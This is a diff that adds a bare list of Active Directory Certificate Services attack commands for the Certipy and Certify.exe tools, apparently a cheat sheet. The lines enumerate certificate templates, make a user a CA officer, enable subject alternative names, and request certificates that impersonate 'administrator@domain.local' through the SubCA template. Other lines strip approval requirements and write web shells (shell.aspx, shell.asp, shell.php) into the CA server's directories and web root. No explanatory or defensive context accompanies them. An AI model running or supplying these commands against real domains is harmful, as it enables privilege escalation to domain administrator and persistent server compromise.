@@ -1,0 +1,14 @@
+certipy find -enabled -u user@domain.local -p password -dc-ip 10.10.10.10
+certipy ca -ca 'DOMAIN-CA' -username user@domain.local -p GoldCrown -add-officer user -dc-ip 10.10.10.10 -target-ip 10.10.10.11
+Certify.exe setconfig /enablesan /restart
+Certify.exe request /template:User /altname:super.adm
+Certify.exe issue /id:[REQUEST ID]
+Certify.exe setconfig /removeapproval /restart
+Certify.exe writefile /ca:SERVER\ca-name /readonly
+Certify.exe writefile /ca:SERVER\ca-name /path:C:\Windows\SystemData\CES\CA-Name\shell.aspx /input:C:\Local\Path\shell.aspx
+Certify.exe writefile /ca:SERVER\ca-name /path:c:\inetpub\wwwroot\shell.asp
+Certify.exe writefile /ca:SERVER\ca-name /path:\\remote.server\share\shell.php /input:C:\Local\path\shell.php
+certipy ca -ca 'DOMAIN-CA' -enable-template 'SubCA' -username user@domain.local -p password -dc-ip 10.10.10.10 -target-ip 10.10.10.11
+certipy req -ca 'DOMAIN-CA' -username user@domain.local -p password -dc-ip 10.10.10.10 -target-ip 10.10.10.11 -template SubCA -upn administrator@domain.local
+certipy ca -ca 'DOMAIN-CA' -issue-request 7 -username user@domain.local -p password -dc-ip 10.10.10.10 -target-ip 10.10.10.11
+certipy req -ca 'DOMAIN-CA' -username user@domain.local -p password -dc-ip 10.10.10.10 -target-ip 10.10.10.11 -retrieve 7
